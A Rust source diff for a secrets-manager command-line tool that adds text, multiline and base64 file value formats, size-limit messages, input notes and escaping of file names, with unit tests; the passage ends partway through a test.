@@ -19,7 +19,11 @@ use std::fs::File;
 use std::io::{self, IsTerminal, Read, Write};
 use std::path::Path;
 
-use seraf_core::{MAX_VALUE_LEN, VariableName, format_utc};
+use base64ct::{Base64, Encoding};
+use seraf_core::{
+    FileName, MAX_FILE_BYTES, MAX_VALUE_LEN, ValueFormat, ValueRuleError, VariableName,
+    check_new_value, format_utc, has_line_break,
+};
 use zeroize::Zeroizing;
 
 use crate::cli::{
@@ -28,7 +32,7 @@ use crate::cli::{
 use crate::commands::{
     EXIT_DENIED, EXIT_ERROR, EXIT_OK, Kind, exit_code_for_error, exit_code_for_response,
 };
-use crate::control::protocol::decode_list;
+use crate::control::protocol::{SetSummary, decode_list};
 use crate::control::{
     ClientError, Request, Response, Secret, Selector, Status, Timeouts, VarEntry, VarLifecycle,
     VarListing, call_with,
@@ -55,6 +59,21 @@ fn say(text: &str) {
 // Pure helpers (no terminal, no socket): unit-tested.
 // ---------------------------------------------------------------------------
 
+/// A value with a NUL byte, on the command line: the approved text of the store, naming the flag.
+pub(crate) const NUL_ADVICE: &str =
+    "A value cannot contain a NUL character. Remove it, or add --format file for binary content.";
+
+/// A value that is not UTF-8, on the command line and in the daemon.
+pub(crate) const NOT_UTF8: &str = "The value is not valid UTF-8. Remove the bytes that are not text, or add --format file for binary content.";
+
+/// `--format text` with a line break.
+pub(crate) const TEXT_LINE_BREAK: &str = "A Text value cannot contain a line break. Add --format multiline for values with line breaks. \
+     echo adds a final line break: use printf '%s' for a one-line value.";
+
+/// A Text or Multiline value over the limit whose size is not known.
+pub(crate) const TOO_LONG_UNKNOWN_SIZE: &str =
+    "The value must be 64 KiB or smaller. It is larger than that.";
+
 /// Why a value is refused. The messages are fixed texts and never contain the value.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub(crate) enum ValueProblem {
@@ -71,14 +90,10 @@ impl std::fmt::Display for ValueProblem {
                 "the value is empty; pass --allow-empty if that is intended \
                  (with `docker exec` and --stdin, -i is needed)",
             ),
-            Self::TooLong => write!(
-                f,
-                "the value is too long: the maximum is {MAX_VALUE_LEN} bytes; shorten it and try again"
-            ),
-            Self::Nul => f.write_str("the value contains a NUL character: remove it and try again"),
-            Self::NotUtf8 => {
-                f.write_str("the value is not valid UTF-8: use a UTF-8 text value and try again")
-            }
+            // The real size is not known here (the input is cut one byte over the limit).
+            Self::TooLong => f.write_str(TOO_LONG_UNKNOWN_SIZE),
+            Self::Nul => f.write_str(NUL_ADVICE),
+            Self::NotUtf8 => f.write_str(NOT_UTF8),
         }
     }
 }
@@ -119,10 +134,33 @@ pub(crate) fn check_value_pair(
 pub(crate) fn trailing_newline_note(bytes: &[u8]) -> Option<&'static str> {
     // One newline splits the bytes into exactly two pieces.
     let one_newline = bytes.split(|b| *b == b'\n').count() == 2;
-    (one_newline && bytes.ends_with(b"\n")).then_some(
-        "note: the value ends with a newline, which is stored as part of it; \
-         strip it, e.g. `tr -d '\\n' < file | serafd var set ... --stdin NAME`",
-    )
+    // Only a Windows line ending needs its carriage return removed too: elsewhere a carriage
+    // return may be meant, and the advice must not delete it.
+    if one_newline && bytes.ends_with(b"\r\n") {
+        Some(
+            "note: the value ends with a newline, which is stored as part of it; \
+             strip it, e.g. `tr -d '\\r\\n' < file | serafd var set ... --stdin NAME`",
+        )
+    } else if one_newline && bytes.ends_with(b"\n") {
+        Some(
+            "note: the value ends with a newline, which is stored as part of it; \
+             strip it, e.g. `tr -d '\\n' < file | serafd var set ... --stdin NAME`",
+        )
+    } else {
+        None
+    }
+}
+
+/// The note for a value with a carriage return that is not part of a CRLF. It suggests no
+/// command: removing it could join two lines, or delete one that was meant.
+pub(crate) const LONE_CR_NOTE: &str = "note: the value contains a carriage return that is not part of a Windows line ending. It was kept. If you did not intend it, check how the value was made.";
+
+/// Whether `bytes` have a carriage return that is not followed by a line feed.
+pub(crate) fn has_lone_cr(bytes: &[u8]) -> bool {
+    bytes
+        .iter()
+        .enumerate()
+        .any(|(i, b)| *b == b'\r' && bytes.get(i + 1) != Some(&b'\n'))
 }
 
 /// The target in words, as the daemon words it.
@@ -283,20 +321,48 @@ impl LsFilter {
     }
 }
 
-/// The listing as a table: SCOPE, REPOSITORY, ENVIRONMENT, NAME, SECURED, VERSION, UPDATED
-/// (UTC), STATE and EXPIRES (UTC). `now` is the daemon's time.
+/// A file name as a terminal shows it: backslashes and control characters escaped, so a name
+/// cannot move the cursor, start a line of its own or pass for another column.
+pub(crate) fn escape_name(name: &str) -> String {
+    use std::fmt::Write as _;
+    let mut out = String::with_capacity(name.len());
+    for c in name.chars() {
+        match c {
+            '\\' => out.push_str("\\\\"),
+            c if c.is_control() => {
+                let _ = write!(out, "\\u{{{:x}}}", u32::from(c));
+            }
+            c => out.push(c),
+        }
+    }
+    out
+}
+
+/// A file's size in KiB with one decimal, rounded up. The stored size is read from the blob
+/// without opening it and can be up to 2 bytes above the file's, so it is not shown in bytes.
+pub(crate) fn file_size_text(bytes: u64) -> String {
+    let tenths = (u128::from(bytes) * 10).div_ceil(1024);
+    format!("{}.{} KiB", tenths / 10, tenths % 10)
+}
+
+/// The listing as a table: SCOPE, REPOSITORY, ENVIRONMENT, NAME, FORMAT, SECURED, VERSION,
+/// UPDATED (UTC), STATE, EXPIRES (UTC), and for a File its SIZE and FILE NAME (escaped). Never
+/// the size of a Text or Multiline value. `now` is the daemon's time.
 pub(crate) fn render_table(entries: &[VarEntry], now: i64) -> String {
-    const COLUMNS: usize = 9;
+    const COLUMNS: usize = 12;
     let mut rows: Vec<[String; COLUMNS]> = vec![[
         "SCOPE".into(),
         "REPOSITORY".into(),
         "ENVIRONMENT".into(),
         "NAME".into(),
+        "FORMAT".into(),
         "SECURED".into(),
         "VERSION".into(),
         "UPDATED (UTC)".into(),
         "STATE".into(),
         "EXPIRES (UTC)".into(),
+        "SIZE".into(),
+        "FILE NAME".into(),
     ]];
     for e in entries {
         rows.push([
@@ -308,6 +374,7 @@ pub(crate) fn render_table(entries: &[VarEntry], now: i64) -> String {
                 .as_ref()
                 .map_or_else(|| "-".into(), ToString::to_string),
             e.name.to_string(),
+            e.format.to_string(),
             if e.secured { "yes" } else { "no" }.into(),
             e.version.to_string(),
             format_utc(e.updated_at),
@@ -315,6 +382,10 @@ pub(crate) fn render_table(entries: &[VarEntry], now: i64) -> String {
             e.lifecycle
                 .and_then(|lc| lc.expires_at)
                 .map_or_else(|| "-".into(), format_utc),
+            e.file_size.map_or_else(|| "-".into(), file_size_text),
+            e.file_name
+                .as_ref()
+                .map_or_else(|| "-".into(), |n| escape_name(n.as_str())),
         ]);
     }
     let mut widths = [0_usize; COLUMNS];
@@ -355,20 +426,25 @@ fn lives_at(entry: &VarEntry, target: &Selector) -> bool {
     }
 }
 
-/// Reads at most [`MAX_VALUE_LEN`] bytes into a zeroizing buffer sized up front.
+/// Reads at most `max` bytes into a zeroizing buffer sized up front.
 ///
 /// One byte more than the maximum is read, so a value that is too long is seen
-/// as such instead of being cut off. The buffer never grows, so no stale copy
-/// is left behind by a reallocation.
-pub(crate) fn read_value_limited(r: impl Read) -> Result<Secret, ValueReadError> {
-    let mut buf = Zeroizing::new(Vec::with_capacity(MAX_VALUE_LEN + 1));
-    r.take(MAX_VALUE_LEN as u64 + 1)
+/// as such instead of being cut off, and nothing past that is read. The buffer never grows,
+/// so no stale copy is left behind by a reallocation.
+pub(crate) fn read_limited(r: impl Read, max: usize) -> Result<Secret, ValueReadError> {
+    let mut buf = Zeroizing::new(Vec::with_capacity(max + 1));
+    r.take(max as u64 + 1)
         .read_to_end(&mut buf)
         .map_err(ValueReadError::Io)?;
-    if buf.len() > MAX_VALUE_LEN {
+    if buf.len() > max {
         return Err(ValueReadError::TooLong);
     }
     Ok(buf)
+}
+
+/// Reads at most [`MAX_VALUE_LEN`] bytes: [`read_limited`] with the limit of a text value.
+pub(crate) fn read_value_limited(r: impl Read) -> Result<Secret, ValueReadError> {
+    read_limited(r, MAX_VALUE_LEN)
 }
 
 /// Why standard input could not be read as a value.
@@ -376,6 +452,135 @@ pub(crate) fn read_value_limited(r: impl Read) -> Result<Secret, ValueReadError>
 pub(crate) enum ValueReadError {
     TooLong,
     Io(io::Error),
+}
+
+/// The refusal of a value over the limit of its format, with the approved text.
+///
+/// `len` is the size only if it is really known; a pipe is read one byte past the limit and no
+/// further, so its size is not, and the text says only that the input is larger.
+pub(crate) fn too_large_text(
+    format: Option<ValueFormat>,
+    len: Option<usize>,
+    file_name: Option<&FileName>,
+) -> String {
+    let name = file_name.map(|n| n.as_str().to_owned());
+    match (format == Some(ValueFormat::File), len) {
+        (true, Some(len)) => ValueRuleError::FileTooLarge { len, name }.to_string(),
+        (true, None) => format!(
+            "The file must be 48 KiB or smaller, which is 64 KiB as base64. {} is larger than that.",
+            name.as_deref().unwrap_or("The file")
+        ),
+        (false, Some(len)) => ValueRuleError::TooLong { len }.to_string(),
+        (false, None) => TOO_LONG_UNKNOWN_SIZE.to_owned(),
+    }
+}
+
+/// A value read from standard input, checked and ready to send. `Debug` shows no content.
+pub(crate) struct Prepared {
+    /// The format it is stored in.
+    pub(crate) format: ValueFormat,
+    /// The value as sent: the text, or for a File its base64.
+    pub(crate) value: Secret,
+    /// A note for standard error once the value is stored, for a value whose only line break is
+    /// the last byte.
+    pub(crate) note: Option<&'static str>,
+    /// A note for standard error once the value is stored, for a value with a carriage return
+    /// that is not part of a CRLF.
+    pub(crate) cr_note: Option<&'static str>,
+}
+
+impl std::fmt::Debug for Prepared {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("Prepared")
+            .field("format", &self.format)
+            .field("value", &"[REDACTED]")
+            .field("note", &self.note)
+            .field("cr_note", &self.cr_note)
+            .finish()
+    }
+}
+
+/// Checks what was read from standard input against the format asked for, picks the format if
+/// none was asked for, and builds what is sent. Runs the rules of `seraf_core` on the raw input
+/// before anything is built from it, so the approved texts show.
+///
+/// - **No format:** input with a line break is Multiline, other input Text.
+/// - **Text:** a line break is refused (the last one too: `echo` adds it).
+/// - **Multiline:** UTF-8 without NUL.
+/// - **File:** any bytes, 1 to [`MAX_FILE_BYTES`]; they are encoded as base64 in a zeroizing
+///   buffer of its exact size, so nothing reallocates and leaves a copy.
+///
+/// The messages never contain the value.
+pub(crate) fn prepare_input(
+    bytes: Secret,
+    format: Option<ValueFormat>,
+    file_name: Option<&FileName>,
+    allow_empty: bool,
+) -> Result<Prepared, String> {
+    if format == Some(ValueFormat::File) {
+        return prepare_file(&bytes, file_name);
+    }
+    if bytes.len() > MAX_VALUE_LEN {
+        return Err(too_large_text(format, Some(bytes.len()), None));
+    }
+    if bytes.contains(&0) {
+        return Err(NUL_ADVICE.to_owned());
+    }
+    let text = std::str::from_utf8(&bytes).map_err(|_| NOT_UTF8.to_owned())?;
+    if bytes.is_empty() && !allow_empty {
+        return Err(ValueProblem::Empty.to_string());
+    }
+    let line_break = has_line_break(text);
+    let chosen = match format {
+        Some(ValueFormat::Text) if line_break => return Err(TEXT_LINE_BREAK.to_owned()),
+        Some(chosen) => chosen,
+        None if line_break => ValueFormat::Multiline,
+        None => ValueFormat::Text,
+    };
+    // The same rules as the daemon's, so a refusal comes before anything is sent.
+    check_new_value(chosen, text, None).map_err(|e| e.to_string())?;
+    // A one-line value that ends with a line break was not asked to be Multiline: say so.
+    let note = if format.is_none() {
+        trailing_newline_note(&bytes)
+    } else {
+        None
+    };
+    // Only for a format that was not asked for: with --format the choice was made.
+    let cr_note = (format.is_none() && has_lone_cr(&bytes)).then_some(LONE_CR_NOTE);
+    Ok(Prepared {
+        format: chosen,
+        value: bytes,
+        note,
+        cr_note,
+    })
+}
+
+fn prepare_file(bytes: &[u8], file_name: Option<&FileName>) -> Result<Prepared, String> {
+    if bytes.is_empty() {
+        return Err(ValueRuleError::FileEmpty.to_string());
+    }
+    if bytes.len() > MAX_FILE_BYTES {
+        return Err(too_large_text(
+            Some(ValueFormat::File),
+            Some(bytes.len()),
+            file_name,
+        ));
+    }
+    // Sized up front: the buffer never grows, so no unwiped copy is left behind.
+    let mut encoded = Zeroizing::new(vec![0_u8; bytes.len().div_ceil(3) * 4]);
+    let written = Base64::encode(bytes, &mut encoded)
+        .map_err(|_| ValueRuleError::FileNotBase64.to_string())?
+        .len();
+    debug_assert_eq!(written, encoded.len());
+    let text =
+        std::str::from_utf8(&encoded).map_err(|_| ValueRuleError::FileNotBase64.to_string())?;
+    check_new_value(ValueFormat::File, text, file_name).map_err(|e| e.to_string())?;
+    Ok(Prepared {
+        format: ValueFormat::File,
+        value: encoded,
+        note: None,
+        cr_note: None,
+    })
 }
 
 // ---------------------------------------------------------------------------
@@ -467,6 +672,7 @@ fn set(args: &VarSetArgs) -> Result<u8, u8> {
     let name = parse_name(&args.name)?;
     let target = args.scope.selector();
     let lifecycle = lifecycle_change(args)?;
+    let file_name = check_format_args(args)?;
     let choice = if args.secured {
         SecuredChoice::Secured
     } else if args.plain {
@@ -483,6 +689,8 @@ fn set(args: &VarSetArgs) -> Result<u8, u8> {
     let socket = args.socket.as_path();
     let words = describe(&target);
     let mut notes: Vec<String> = Vec::new();
+    // The format and file name of the version this one replaces, to say what the change loses.
+    let mut previous: Option<Previous> = None;
     let existing = match list(socket, Kind::VarSet, &target)? {
         Listing::Found(listing) => {
             let found = listing
@@ -493,6 +701,10 @@ fn set(args: &VarSetArgs) -> Result<u8, u8> {
             let stored = found.and_then(|e| e.lifecycle).and_then(|lc| lc.expires_at);
             precheck_expiry(lifecycle.expiry, stored, listing.now, "--expires never")
                 .map_err(|why| fail(&why))?;
+            previous = found.map(|e| Previous {
+                format: e.format,
+                file_name: e.file_name.clone(),
+            });
             found.map(|e| (e.version, e.secured))
         }
         Listing::Missing(why) => {
@@ -516,10 +728,22 @@ fn set(args: &VarSetArgs) -> Result<u8, u8> {
     }
     eprintln!("{}", plan_line(&name, &words, existing, choice));
 
-    let value = if args.stdin {
-        stdin_value(args.allow_empty)?
+    // What was noticed in the input. It is said once the value is stored, when it is true.
+    let mut input_notes: Vec<String> = Vec::new();
+    let (format, value) = if args.stdin {
+        let prepared = stdin_value(args.format, file_name.as_ref(), args.allow_empty)?;
+        input_notes.extend(prepared.note.map(|note| format!("serafd: {note}")));
+        input_notes.extend(prepared.cr_note.map(str::to_owned));
+        (prepared.format, prepared.value)
     } else {
-        enter_value(&name, args.allow_empty)?
+        // The terminal takes one line, so it is Text (a format other than Text was refused).
+        (ValueFormat::Text, enter_value(&name, args.allow_empty)?)
+    };
+    let context = SetContext {
+        input_notes,
+        previous,
+        explicit_format: args.format.is_some(),
+        has_file_name: file_name.is_some(),
     };
     let request = Request::VarSet {
         target,
@@ -527,12 +751,163 @@ fn set(args: &VarSetArgs) -> Result<u8, u8> {
         secured: choice,
         create: args.create,
         lifecycle,
+        format,
+        file_name: file_name.map(|n| n.as_str().to_owned()),
         value,
     };
-    Ok(conclude(
-        Kind::VarSet,
+    Ok(conclude_set(
         call_with(socket, &request, Timeouts::INTERACTIVE),
+        &context,
     ))
+}
+
+/// Checks `--format` and `--file-name` before the daemon is asked or anything is typed, and
+/// returns the validated file name. A usage error (exit 2) says what to do instead.
+fn check_format_args(args: &VarSetArgs) -> Result<Option<FileName>, u8> {
+    if args.file_name.is_some() && args.format != Some(ValueFormat::File) {
+        return Err(usage(&ValueRuleError::FileNameWithoutFile.to_string()));
+    }
+    let file_name = args
+        .file_name
+        .as_deref()
+        .map(FileName::new)
+        .transpose()
+        .map_err(|e| usage(&e.to_string()))?;
+    if let Some(format @ (ValueFormat::Multiline | ValueFormat::File)) = args.format
+        && !args.stdin
+    {
+        return Err(usage(&format!(
+            "--format {format} needs --stdin, because the terminal prompt takes one line of text. \
+             Add --stdin and give the value on standard input, \
+             for example `serafd var set ... --format {format} --stdin < FILE`."
+        )));
+    }
+    Ok(file_name)
+}
+
+/// The format and file name of the version that a `set` replaces.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub(crate) struct Previous {
+    pub(crate) format: ValueFormat,
+    pub(crate) file_name: Option<FileName>,
+}
+
+/// What `set` knew before it asked, to compare with the answer.
+#[derive(Clone, Debug)]
+pub(crate) struct SetContext {
+    /// Notes about the input, to print once it is stored. They never contain content.
+    pub(crate) input_notes: Vec<String>,
+    /// The replaced version; `None` for a new variable. It was read before the value was
+    /// entered, so a change by someone else in between can make a note about it inexact.
+    pub(crate) previous: Option<Previous>,
+    /// Whether `--format` was given.
+    pub(crate) explicit_format: bool,
+    /// Whether `--file-name` was given.
+    pub(crate) has_file_name: bool,
+}
+
+/// The note when normalization changed a Multiline value.
+pub(crate) const CRLF_NOTE: &str = "note: Windows line endings were changed to LF. To keep the bytes exactly, use --format file (at most 48 KiB).";
+/// The note when a leading byte order mark was removed.
+pub(crate) const BOM_NOTE: &str = "note: a byte order mark at the start was removed. To keep the bytes exactly, use --format file (at most 48 KiB).";
+
+/// A word for a POSIX shell: as it is if it has only ASCII letters, digits, `.`, `_` and `-`,
+/// otherwise in single quotes with each `'` written as `'\''`.
+fn shell_word(s: &str) -> String {
+    let plain = !s.is_empty()
+        && s.bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'_' | b'-'));
+    if plain { s.to_owned() } else { quoted(s) }
+}
+
+/// `s` in single quotes for a POSIX shell. Also used where a name is mentioned in a sentence,
+/// so that a name made of words cannot pose as part of the message.
+fn quoted(s: &str) -> String {
+    format!("'{}'", s.replace('\'', "'\\''"))
+}
+
+/// `--file-name NAME` for a shell. A name that starts with `-` is joined with `=`, because
+/// otherwise it would be read as another option.
+pub(crate) fn file_name_flag(name: &str) -> String {
+    if name.starts_with('-') {
+        format!("--file-name={}", shell_word(name))
+    } else {
+        format!("--file-name {}", shell_word(name))
+    }
+}
+
+/// The notes for standard error after a `set` went through, in order: what was noticed in the
+/// input, what normalization changed, then what replacing the old version lost. Fixed texts; they never contain content.
+pub(crate) fn set_notes(summary: &SetSummary, context: &SetContext) -> Vec<String> {
+    let mut notes = context.input_notes.clone();
+    if summary.normalized.crlf {
+        notes.push(CRLF_NOTE.to_owned());
+    }
+    if summary.normalized.bom {
+        notes.push(BOM_NOTE.to_owned());
+    }
+    if let Some(previous) = &context.previous {
+        // A format that was asked for is not a surprise.
+        if previous.format != summary.format && !context.explicit_format {
+            // The old file name goes with it, or following the advice would lose the name.
+            let name = previous
+                .file_name
+                .as_ref()
+                .map(|n| format!(" {}", file_name_flag(n.as_str())))
+                .unwrap_or_default();
+            // No full stop after the options: it would be copied along with them.
+            notes.push(if previous.format == ValueFormat::Text {
+                // Without --format only a line break leaves Text, and --format text refuses it.
+                format!(
+                    "note: the format changed from text to {}, because the value has a line break. To keep text, set the value again without the line break.",
+                    summary.format
+                )
+            } else {
+                format!(
+                    "note: the format changed from {old} to {new}. To keep it, set the value again with: --stdin --format {old}{name}",
+                    old = previous.format,
+                    new = summary.format
+                )
+            });
+        }
+        if let Some(old) = &previous.file_name
+            && summary.format == ValueFormat::File
+            && !context.has_file_name
+        {
+            notes.push(format!(
+                "note: the file name {} was removed. To keep it, set the value again with: --stdin --format file {}",
+                quoted(&escape_name(old.as_str())),
+                file_name_flag(old.as_str())
+            ));
+        }
+    }
+    notes
+}
+
+/// Reports the answer to a `set`: the daemon's message on standard output, then each warning on
+/// standard error after `warning: ` and each note (ADR 0026; the exit code stays 0).
+fn conclude_set(result: Result<Response, ClientError>, context: &SetContext) -> u8 {
+    match result {
+        Ok(resp) if resp.status == Status::Ok => {
+            say(&resp.message);
+            match SetSummary::decode(&resp.body) {
+                Ok(summary) => {
+                    for warning in &summary.warnings {
+                        eprintln!("warning: {}", warning.text());
+                    }
+                    for note in set_notes(&summary, context) {
+                        eprintln!("{note}");
+                    }
+                    EXIT_OK
+                }
+                Err(e) => {
+                    eprintln!("serafd: {}", ClientError::Protocol(e));
+                    EXIT_ERROR
+                }
+            }
+        }
+        other => conclude(Kind::VarSet, other),
+    }
 }
 
 /// The lifecycle that the flags of `var set` ask for.
@@ -594,8 +969,21 @@ fn missing_parts(socket: &Path, target: &Selector) -> Result<Vec<String>, u8> {
     }
 }
 
-/// Reads the value from standard input (a pipe or a file).
-fn stdin_value(allow_empty: bool) -> Result<Secret, u8> {
+/// Reads the value from standard input (a pipe or a file) and checks it.
+///
+/// At most 65,536 bytes are read for text and 49,152 for a file, plus one byte to see that the
+/// input is larger. The size of the file is not used: standard input may start anywhere in it,
+/// and what is left to read is what counts.
+fn stdin_value(
+    format: Option<ValueFormat>,
+    file_name: Option<&FileName>,
+    allow_empty: bool,
+) -> Result<Prepared, u8> {
+    let max = if format == Some(ValueFormat::File) {
+        MAX_FILE_BYTES
+    } else {
+        MAX_VALUE_LEN
+    };
     // A duplicate of fd 0 read directly: the standard library's stdin keeps an
     // internal buffer that is not zeroized.
     let fd = nix::unistd::dup(io::stdin()).map_err(|e| {
@@ -603,20 +991,20 @@ fn stdin_value(allow_empty: bool) -> Result<Secret, u8> {
             "cannot read stdin: {e}: check the pipe or file and try again"
         ))
     })?;
-    let value = match read_value_limited(File::from(fd)) {
+    let input = File::from(fd);
+    let bytes = match read_limited(input, max) {
         Ok(v) => v,
-        Err(ValueReadError::TooLong) => return Err(fail(&ValueProblem::TooLong.to_string())),
+        // Only one byte over the limit was read: the real size is not known.
+        Err(ValueReadError::TooLong) => {
+            return Err(fail(&too_large_text(format, None, file_name)));
+        }
         Err(ValueReadError::Io(e)) => {
             return Err(fail(&format!(
                 "cannot read stdin: {e}: check the pipe or file and try again"
             )));
         }
     };
-    check_value(&value, allow_empty).map_err(|p| fail(&p.to_string()))?;
-    if let Some(note) = trailing_newline_note(&value) {
-        eprintln!("serafd: {note}");
-    }
-    Ok(value)
+    prepare_input(bytes, format, file_name, allow_empty).map_err(|why| fail(&why))
 }
 
 /// One hidden prompt; a refused line is reported and read as `None`.
@@ -815,6 +1203,9 @@ mod tests {
             secured,
             version: 3,
             updated_at: 951_782_400,
+            format: ValueFormat::Text,
+            file_name: None,
+            file_size: None,
             lifecycle: Some(VarLifecycle {
                 enabled: true,
                 expires_at: None,
@@ -867,8 +1258,20 @@ mod tests {
 
     #[test]
     fn the_trailing_newline_note_is_for_a_lone_final_newline() {
-        assert!(trailing_newline_note(b"secret\n").is_some());
-        assert!(trailing_newline_note(b"secret\r\n").is_some());
+        // A carriage return inside may be meant, so the advice leaves it.
+        for value in [&b"secret\n"[..], b"a\rb\n"] {
+            assert!(
+                trailing_newline_note(value)
+                    .unwrap()
+                    .contains("`tr -d '\\n' < file | serafd var set ... --stdin NAME`")
+            );
+        }
+        // The advice removes a carriage return too, for a file from Windows.
+        assert!(
+            trailing_newline_note(b"secret\r\n")
+                .unwrap()
+                .contains("`tr -d '\\r\\n' < file | serafd var set ... --stdin NAME`")
+        );
         assert!(trailing_newline_note(b"secret").is_none());
         assert!(trailing_newline_note(b"").is_none());
         // A multi-line value (a key) ends with its newline on purpose.
@@ -895,6 +1298,556 @@ mod tests {
         assert!(read_value_limited(&b""[..]).unwrap().is_empty());
         // Bytes are kept as they are, newline included.
         assert_eq!(&**read_value_limited(&b"a\nb\n"[..]).unwrap(), b"a\nb\n");
+    }
+
+    // ---- Formats and file names (ADR 0026) ----
+
+    fn bytes(b: &[u8]) -> Secret {
+        Zeroizing::new(b.to_vec())
+    }
+
+    fn fname(name: &str) -> FileName {
+        FileName::new(name).unwrap()
+    }
+
+    fn prep(
+        input: &[u8],
+        format: Option<ValueFormat>,
+        name: Option<&FileName>,
+    ) -> Result<Prepared, String> {
+        prepare_input(bytes(input), format, name, false)
+    }
+
+    #[test]
+    fn without_a_format_a_line_break_makes_multiline_and_other_input_text() {
+        for (input, want) in [
+            (&b"token"[..], ValueFormat::Text),
+            (b"a b c", ValueFormat::Text),
+            ("şifre 🔑".as_bytes(), ValueFormat::Text),
+            (b"a\nb", ValueFormat::Multiline),
+            (b"a\r\nb", ValueFormat::Multiline),
+            (b"key\n", ValueFormat::Multiline),
+            (b"a\rb", ValueFormat::Multiline),
+        ] {
+            let got = prep(input, None, None).unwrap();
+            assert_eq!(got.format, want, "{input:?}");
+            // The bytes are sent as they were read: the daemon normalizes.
+            assert!(got.value.as_slice() == input);
+        }
+    }
+
+    #[test]
+    fn a_one_line_value_with_and_without_a_final_line_break() {
+        // `printf token`: Text, no note.
+        let p = prep(b"token", None, None).unwrap();
+        assert_eq!((p.format, p.note.is_some()), (ValueFormat::Text, false));
+        // `echo token`: today's behaviour is kept (the line break is part of the value, with a
+        // note), now stored as Multiline because Text refuses line breaks.
+        let p = prep(b"token\n", None, None).unwrap();
+        assert_eq!(p.format, ValueFormat::Multiline);
+        assert!(p.value.as_slice() == b"token\n");
+        assert!(p.note.unwrap().contains("ends with a newline"));
+        // A key has no note: its final line break is on purpose.
+        let p = prep(b"line 1\nline 2\n", None, None).unwrap();
+        assert_eq!((p.format, p.note), (ValueFormat::Multiline, None));
+        // Asking for Multiline says nothing: it was chosen.
+        let p = prep(b"token\n", Some(ValueFormat::Multiline), None).unwrap();
+        assert_eq!((p.format, p.note), (ValueFormat::Multiline, None));
+    }
+
+    #[test]
+    fn text_with_a_line_break_is_refused_naming_multiline() {
+        for input in [&b"a\nb"[..], b"token\n", b"a\r\nb", b"a\rb"] {
+            let why = prep(input, Some(ValueFormat::Text), None).unwrap_err();
+            assert!(why.contains("--format multiline"), "{why}");
+            assert!(
+                why.starts_with("A Text value cannot contain a line break."),
+                "{why}"
+            );
+        }
+        assert!(prep(b"token", Some(ValueFormat::Text), None).is_ok());
+        // The refusal never contains the value.
+        let why = prep(b"zq-marker\nx", Some(ValueFormat::Text), None).unwrap_err();
+        assert!(!why.contains("marker"));
+    }
+
+    #[test]
+    fn input_that_is_not_text_is_refused_with_the_advice_to_add_format_file() {
+        for format in [None, Some(ValueFormat::Text), Some(ValueFormat::Multiline)] {
+            for input in [&b"a\0b"[..], &[0xff, 0xfe][..], b"\x00"] {
+                let why = prep(input, format, None).unwrap_err();
+                assert!(why.contains("--format file"), "{why}");
+            }
+        }
+        // As a file, the same bytes are fine.
+        let p = prep(&[0xff, 0xfe, 0, 1], Some(ValueFormat::File), None).unwrap();
+        assert_eq!(p.format, ValueFormat::File);
+    }
+
+    #[test]
+    fn a_file_is_base64_in_a_buffer_of_its_exact_size() {
+        let name = fname("k.p12");
+        for len in [1_usize, 2, 3, 4, 100, MAX_FILE_BYTES - 1, MAX_FILE_BYTES] {
+            let raw: Vec<u8> = (0..len).map(|i| u8::try_from(i % 251).unwrap()).collect();
+            let p = prep(&raw, Some(ValueFormat::File), Some(&name)).unwrap();
+            assert_eq!(p.format, ValueFormat::File);
+            assert_eq!(p.value.len(), len.div_ceil(3) * 4);
+            // Sized up front: no reallocation left a copy behind.
+            assert_eq!(p.value.capacity(), p.value.len());
+            let back = Base64::decode_vec(std::str::from_utf8(&p.value).unwrap()).unwrap();
+            assert!(back == raw, "round trip of {len} bytes");
+        }
+        // 48 KiB is the base64 of exactly the largest value.
+        let p = prep(&vec![0_u8; MAX_FILE_BYTES], Some(ValueFormat::File), None).unwrap();
+        assert_eq!(p.value.len(), MAX_VALUE_LEN);
+    }
+
+    #[test]
+    fn the_file_and_text_size_limits_are_exact_with_the_approved_texts() {
+        let file = |len: usize, name: Option<&FileName>| {
+            prep(&vec![1_u8; len], Some(ValueFormat::File), name)
+        };
+        assert!(file(MAX_FILE_BYTES, None).is_ok());
+        assert_eq!(
+            file(MAX_FILE_BYTES + 1, Some(&fname("release.jks"))).unwrap_err(),
+            "The file must be 48 KiB or smaller, which is 64 KiB as base64. release.jks is 48.1 KiB."
+        );
+        assert_eq!(
+            file(MAX_FILE_BYTES + 1, None).unwrap_err(),
+            "The file must be 48 KiB or smaller, which is 64 KiB as base64. The file is 48.1 KiB."
+        );
+        assert_eq!(
+            file(0, None).unwrap_err(),
+            "The file is empty. Choose a file that has content."
+        );
+        for format in [None, Some(ValueFormat::Text), Some(ValueFormat::Multiline)] {
+            assert!(prep(&vec![b'x'; MAX_VALUE_LEN], format, None).is_ok());
+            assert_eq!(
+                prep(&vec![b'x'; MAX_VALUE_LEN + 1], format, None).unwrap_err(),
+                "The value must be 64 KiB or smaller. It is 64.1 KiB."
+            );
+        }
+        // Multiline at the limit with line breaks.
+        let multi = "x\n".repeat(MAX_VALUE_LEN / 2);
+        assert!(prep(multi.as_bytes(), None, None).is_ok());
+    }
+
+    #[test]
+    fn a_size_that_is_not_known_is_not_made_up() {
+        let name = fname("release.jks");
+        assert_eq!(
+            too_large_text(Some(ValueFormat::File), None, Some(&name)),
+            "The file must be 48 KiB or smaller, which is 64 KiB as base64. release.jks is larger than that."
+        );
+        assert_eq!(
+            too_large_text(Some(ValueFormat::File), None, None),
+            "The file must be 48 KiB or smaller, which is 64 KiB as base64. The file is larger than that."
+        );
+        for format in [None, Some(ValueFormat::Text), Some(ValueFormat::Multiline)] {
+            assert_eq!(
+                too_large_text(format, None, None),
+                "The value must be 64 KiB or smaller. It is larger than that."
+            );
+        }
+        // The terminal prompt and the checks of a value have no size either.
+        assert_eq!(
+            ValueProblem::TooLong.to_string(),
+            "The value must be 64 KiB or smaller. It is larger than that."
+        );
+        // A size that is known is shown.
+        assert_eq!(
+            too_large_text(None, Some(MAX_VALUE_LEN + 1), None),
+            "The value must be 64 KiB or smaller. It is 64.1 KiB."
+        );
+    }
+
+    #[test]
+    fn a_lone_carriage_return_is_noted_only_when_no_format_was_asked_for() {
+        assert!(!has_lone_cr(b"a\r\nb\r\n"));
+        assert!(has_lone_cr(b"a\rb"));
+        assert!(has_lone_cr(b"a\r"));
+        assert!(has_lone_cr(b"a\r\r\nb"));
+        assert!(!has_lone_cr(b"abc"));
